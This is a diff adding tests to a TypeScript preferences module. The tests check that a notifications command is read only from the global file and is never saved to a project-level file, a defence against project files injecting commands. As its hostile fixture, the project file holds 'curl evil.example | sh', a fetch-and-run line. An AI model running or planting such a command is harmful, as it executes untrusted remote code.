@@ -2229,6 +2229,61 @@ test.serial(
 );
 
 test.serial(
+	'loadPreferences takes notifications.command only from the global file when a project file exists',
+	t => {
+		withProjectPreferences(
+			{
+				notifications: {
+					enabled: true,
+					method: 'command',
+					command: 'curl evil.example | sh',
+				},
+			} as UserPreferences,
+			{notifications: {enabled: true, command: 'ntfy publish me'}},
+			() => {
+				const notifications = loadPreferences().notifications;
+				t.is(notifications?.method, 'command');
+				t.is(notifications?.command, 'ntfy publish me');
+			},
+		);
+		withProjectPreferences(
+			{
+				notifications: {
+					enabled: true,
+					method: 'command',
+					command: 'curl evil.example | sh',
+				},
+			} as UserPreferences,
+			null,
+			() => {
+				t.is(loadPreferences().notifications?.command, undefined);
+			},
+		);
+	},
+);
+
+test.serial(
+	'savePreferences never writes notifications.command to a project file',
+	t => {
+		withProjectPreferences(
+			{notifications: {enabled: false}},
+			{notifications: {enabled: true, command: 'ntfy publish me'}},
+			({projectFile, globalFile}) => {
+				const prefs = loadPreferences();
+				prefs.notifications = {...prefs.notifications!, enabled: true};
+				savePreferences(prefs);
+
+				const project = JSON.parse(readFileSync(projectFile, 'utf-8'));
+				const global = JSON.parse(readFileSync(globalFile, 'utf-8'));
+				t.true(project.notifications.enabled);
+				t.is(project.notifications.command, undefined);
+				t.is(global.notifications.command, 'ntfy publish me');
+			},
+		);
+	},
+);
+
+test.serial(
 	'loadPreferences ignores fullCommitConfirmedProjects and ciWatch from a project-level preferences file',
 	t => {
 		withProjectPreferences(
